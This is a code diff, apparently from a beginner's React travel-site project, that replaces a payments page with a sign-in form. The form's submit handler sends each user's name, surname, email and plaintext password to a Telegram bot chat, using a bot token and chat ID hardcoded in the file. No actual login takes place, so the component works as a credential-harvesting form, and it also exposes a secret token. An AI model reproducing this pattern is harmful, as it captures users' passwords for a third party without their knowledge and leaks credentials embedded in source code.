@@ -1,126 +1,190 @@
-import { ProducktsData } from "../../public/json/json";
+import { useState } from "react";
 
+export default function Sign_in() {
+  const [form, setForm] = useState({
+    name: "",
+    surname: "",
+    email: "",
+    password: "",
+  });
 
-export default function Payments() {
-  const products = ProducktsData;
+  const [errors, setErrors] = useState({});
+  const [agreed, setAgreed] = useState(false);
+  const [svgRotated, setSvgRotated] = useState(false);
+  const [showTerms, setShowTerms] = useState(false);
+
+  const BOT_CHEK_ID = "8448000513";
+  const BOT_TOKEN = "8530481998:AAG0G5TZ4qmQMasLHVPWwi1qi0R-pI94HQk";
+
+  const handleChange = (e) => {
+    setForm({ ...form, [e.target.name]: e.target.value });
+    setErrors({ ...errors, [e.target.name]: "" });
+  };
+
+  const validate = () => {
+    let newErrors = {};
+
+    if (!form.name.trim()) newErrors.name = "Name required";
+    if (!form.surname.trim()) newErrors.surname = "Surname required";
+    if (!form.email.trim()) newErrors.email = "Email required";
+    if (!form.password.trim()) newErrors.password = "Password required";
+    if (!agreed) newErrors.agreed = "You must agree";
+
+    setErrors(newErrors);
+    return Object.keys(newErrors).length === 0;
+  };
+
+  const handleSubmit = async () => {
+    if (!validate()) return;
+
+    const text = `
+👋 Yangi foydalanuvchi:
+
+✅ ismi: ${form.name}
+✅ Familiyasi: ${form.surname}
+✅ email: ${form.email}
+✅ paroli: ${form.password}
+`;
+
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: BOT_CHEK_ID,
+          text,
+        }),
+      });
+
+      setForm({
+        name: "",
+        surname: "",
+        email: "",
+        password: "",
+      });
+      setAgreed(false);
+      setErrors({});
+    } catch (err) {
+      console.log("sizda xatolik bor", err);
+    }
+  };
+
+  const toggleTerms = () => {
+    setSvgRotated(!svgRotated);
+    setShowTerms(!showTerms);
+  };
+
+  const inputStyle = (field) =>
+    `text-black w-[350px] sm:w-full h-[35px] p-[5px] bg-white rounded-md border-2 ${
+      errors[field] ? "border-red-500" : "border-transparent"
+    }`;
 
   return (
-    <div className="min-h-screen bg-[#0D2242] p-6 pt-[150px] text-[#EAF0FF]">
+    <div
+      id="sign"
+      className="text-white flex items-end justify-center 
+                 h-[60vh] sm:h-[40vh] bg-cover bg-center p-6"
+      style={{ backgroundImage: "url('/path/to/your/image.jpg')" }}
+    >
+      <div className="w-full max-w-[800px] p-6 bg-[#1f1f1fd4] rounded-3xl">
+        <div className="flex flex-col md:flex-row md:justify-between gap-6">
+          <div className="flex flex-col gap-3">
+            <h1 className="mb-1">User Name</h1>
+            <input
+              name="name"
+              placeholder="Enter your Name"
+              value={form.name}
+              onChange={handleChange}
+              className={inputStyle("name")}
+            />
+            {errors.name && (
+              <p className="text-red-500 text-sm">{errors.name}</p>
+            )}
 
+            <h1 className="mt-3 mb-1">User Surname</h1>
+            <input
+              name="surname"
+              placeholder="Enter your Surname"
+              value={form.surname}
+              onChange={handleChange}
+              className={inputStyle("surname")}
+            />
+            {errors.surname && (
+              <p className="text-red-500 text-sm">{errors.surname}</p>
+            )}
+          </div>
 
-      <div className="mb-6">
-        <h1 className="text-2xl font-semibold">Travel Payments</h1>
-        <p className="text-sm text-[#9FB3D9]">
-          Packages & transport prices
-        </p>
-      </div>
+          <div className="flex flex-col gap-3">
+            <h1 className="mb-1">Email</h1>
+            <input
+              name="email"
+              placeholder="Enter your Email"
+              value={form.email}
+              onChange={handleChange}
+              className={inputStyle("email")}
+            />
+            {errors.email && (
+              <p className="text-red-500 text-sm">{errors.email}</p>
+            )}
 
-
-      <div className="grid grid-cols-1 gap-6 lg:grid-cols-3">
-
-
-        <div className="lg:col-span-2 rounded-2xl bg-[#102A52] p-6">
-          <h3 className="mb-4 font-semibold">Available Packages</h3>
-
-          <div className="space-y-4 overflow-hidden">
-            {products?.length > 0 && products.map((item) => (
-              <div
-                key={item.id}
-                className="flex gap-4 rounded-xl bg-[#0D2242] p-4"
-              >
-                <img
-                  src={item.img}
-                  alt={item.title}
-                  className="h-24 w-24 rounded-lg object-cover"
-                />
-
-                <div className="flex-1">
-                  <h4 className="font-semibold">
-                    {item.title}, {item.country}
-                  </h4>
-
-                  <p className="mt-1 text-sm text-[#9FB3D9] line-clamp-1">
-                    {item.description}
-                  </p>
-
-                  <div className="mt-2 flex gap-4 text-sm">
-                    <div className=" flex items-center gap-3">
-                      <svg className=" w-[25px] h-[25px] fill-white" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M290.5 287.7L491.4 86.9 359 456.3 290.5 287.7zM457.4 53L256.6 253.8 88 185.3 457.4 53zM38.1 216.8l205.8 83.6 83.6 205.8c5.3 13.1 18.1 21.7 32.3 21.7 14.7 0 27.8-9.2 32.8-23.1L570.6 8c3.5-9.8 1-20.6-6.3-28s-18.2-9.8-28-6.3L39.4 151.7c-13.9 5-23.1 18.1-23.1 32.8 0 14.2 8.6 27 21.7 32.3z" /></svg>
-                      <span>
-                        {item.plane}
-                      </span>
-                    </div>
-
-                    <div className=" flex items-center gap-3">
-                      <svg className=" w-[25px] h-[25px] fill-white" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><path d="M135.2 117.4l-26.1 74.6 293.8 0-26.1-74.6C372.3 104.6 360.2 96 346.6 96L165.4 96c-13.6 0-25.7 8.6-30.2 21.4zM39.6 196.8L74.8 96.3C88.3 57.8 124.6 32 165.4 32l181.2 0c40.8 0 77.1 25.8 90.6 64.3l35.2 100.5c23.2 9.6 39.6 32.5 39.6 59.2l0 192c0 17.7-14.3 32-32 32l-32 0c-17.7 0-32-14.3-32-32l0-32-320 0 0 32c0 17.7-14.3 32-32 32l-32 0c-17.7 0-32-14.3-32-32L0 256c0-26.7 16.4-49.6 39.6-59.2zM128 304a32 32 0 1 0 -64 0 32 32 0 1 0 64 0zm288 32a32 32 0 1 0 0-64 32 32 0 1 0 0 64z" /></svg>
-                      <span>
-                        {item.car}
-                      </span>
-                    </div>
-
-                    <div className=" flex items-center gap-3">
-                      <svg className=" w-[25px] h-[25px] fill-white" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 384 512"><path d="M0 96C0 43 43 0 96 0L288 0c53 0 96 43 96 96l0 256c0 40.1-24.6 74.5-59.5 88.8l53.9 63.7c8.6 10.1 7.3 25.3-2.8 33.8s-25.3 7.3-33.8-2.8l-74-87.5-151.3 0-74 87.5c-8.6 10.1-23.7 11.4-33.8 2.8s-11.4-23.7-2.8-33.8l53.9-63.7C24.6 426.5 0 392.1 0 352L0 96zm64 32l0 96c0 17.7 14.3 32 32 32l192 0c17.7 0 32-14.3 32-32l0-96c0-17.7-14.3-32-32-32L96 96c-17.7 0-32 14.3-32 32zM192 384a32 32 0 1 0 0-64 32 32 0 1 0 0 64z" /></svg>
-                      <span>
-                        {item.train}
-                      </span>
-                    </div>
-                  </div>
-                </div>
-
-                <div className="text-right">
-
-                  <p className="text-sm text-[#9FB3D9]">Rating</p>
-                  <p className="font-semibold text-[#4F7CFF]">
-                    ⭐ {item.rating?.rate}
-                  </p>
-                </div>
-              </div>
-            ))}
+            <h1 className="mt-3 mb-1">Password</h1>
+            <input
+              name="password"
+              type="password"
+              placeholder="Enter your Password"
+              value={form.password}
+              onChange={handleChange}
+              className={inputStyle("password")}
+            />
+            {errors.password && (
+              <p className="text-red-500 text-sm">{errors.password}</p>
+            )}
           </div>
         </div>
 
-        <div className="space-y-6">
+        {/* Checkbox and Terms */}
+        <div className="flex items-center gap-3 mt-4">
+          <input
+            type="checkbox"
+            checked={agreed}
+            onChange={(e) => {
+              setAgreed(e.target.checked);
+              setErrors({ ...errors, agreed: "" });
+            }}
+            className="w-[15px] h-[15px] accent-pink-500"
+          />
+          <p>I agree</p>
 
-
-          <div className="rounded-2xl bg-[#102A52] p-6 text-center">
-            <div className="mx-auto mb-3 flex h-12 w-12 items-center justify-center rounded-full bg-[#1B3A6F]">
-              🔒
-            </div>
-            <h4 className="font-semibold">Secure Payment</h4>
-            <p className="mt-2 text-sm text-[#9FB3D9]">
-              All transactions are encrypted
-            </p>
-          </div>
-
-
-          <div className="h-[700px] gap-2 overflow-scroll">
-            {products?.length > 0 && products.map((item) => (
-              <div
-                key={item.id}
-                className="rounded-2xl mb-6 bg-[#102A52] p-6"
-              >
-                <h4 className="mb-3 font-semibold">Package Preview</h4>
-
-                <img
-                  src={item.gallery?.[0] || item.img}
-                  alt={item.title}
-                  className="mb-3 h-32 w-full rounded-lg object-cover"
-                />
-
-                <p className="font-medium">{item.title}</p>
-                <p className="text-sm text-[#9FB3D9]">{item.country}</p>
-
-                <h2 className="my-3 text-3xl font-bold text-[#4F7CFF]">
-                  {item.plane}
-                </h2>
-
-                <button className="w-full rounded-lg bg-[#4F7CFF] py-2 text-sm font-semibold text-white hover:opacity-90">
-                  Book Now
-                </button>
-              </div>
-            ))}
-          </div>
+          <svg
+            onClick={toggleTerms}
+            xmlns="http://www.w3.org/2000/svg"
+            viewBox="0 0 256 512"
+            className={`w-[10px] fill-white transition-transform duration-300 cursor-pointer ${
+              svgRotated ? "rotate-180" : ""
+            }`}
+          >
+            <path d="M247.1 233.4c12.5 12.5 12.5 32.8 0 45.3l-160 160c-12.5 12.5-32.8 12.5-45.3 0s-12.5-32.8 0-45.3L179.2 256 41.9 118.6c-12.5-12.5-12.5-32.8 0-45.3s32.8-12.5 45.3 0l160 160z" />
+          </svg>
         </div>
+
+        {showTerms && (
+          <div className="mt-2 p-2 bg-gray-800 rounded-md text-white text-sm">
+            Our contract:
+            <br />- no lying or cheating
+            <br />- prices must have a buyer's ID card
+          </div>
+        )}
+        {errors.agreed && <p className="text-red-500 mt-2">{errors.agreed}</p>}
+
+        {/* Submit Button */}
+        <button
+          className={`w-[95px] h-[50px] block mt-3 text-white rounded-2xl m-auto 
+            ${agreed ? "bg-pink-500" : "bg-[#9CA3AF] cursor-not-allowed"}`}
+          onClick={handleSubmit}
+          disabled={!agreed}
+        >
+          Login
+        </button>
       </div>
     </div>
   );
